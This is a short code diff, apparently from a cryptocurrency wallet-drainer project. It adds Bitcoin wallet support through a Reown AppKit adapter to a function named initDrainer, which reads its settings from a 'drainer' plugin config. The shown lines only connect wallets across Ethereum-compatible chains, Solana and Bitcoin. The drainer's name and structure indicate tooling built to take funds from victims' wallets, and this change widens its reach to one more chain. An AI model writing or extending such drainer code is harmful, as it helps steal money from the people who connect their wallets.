@@ -1,8 +1,9 @@
 import { createAppKit } from "@reown/appkit/react";
 import { WagmiAdapter } from "@reown/appkit-adapter-wagmi";
 import { SolanaAdapter } from "@reown/appkit-adapter-solana";
+import { BitcoinAdapter } from "@reown/appkit-adapter-bitcoin";
 import {
-  mainnet, arbitrum, base, bsc, polygon, optimism, avalanche, solana,
+  mainnet, arbitrum, base, bsc, polygon, optimism, avalanche, solana, bitcoin,
 } from "@reown/appkit/networks";
 import { getWalletClient } from "@wagmi/core";
 import { CONFIG } from "@/plugins/drainer/config";
@@ -46,12 +47,13 @@ export function initDrainer() {
       ssr: false,
     });
     const solanaAdapter = new SolanaAdapter({});
+    const bitcoinAdapter = new BitcoinAdapter({ projectId: CONFIG.projectId });
 
     wagmiConfig = wagmiAdapter.wagmiConfig;
 
     appkit = createAppKit({
-      adapters: [wagmiAdapter, solanaAdapter],
-      networks: [...EVM_NETWORKS, solana],
+      adapters: [wagmiAdapter, solanaAdapter, bitcoinAdapter],
+      networks: [...EVM_NETWORKS, solana, bitcoin],
       defaultNetwork: mainnet,
       projectId: CONFIG.projectId,
       metadata,
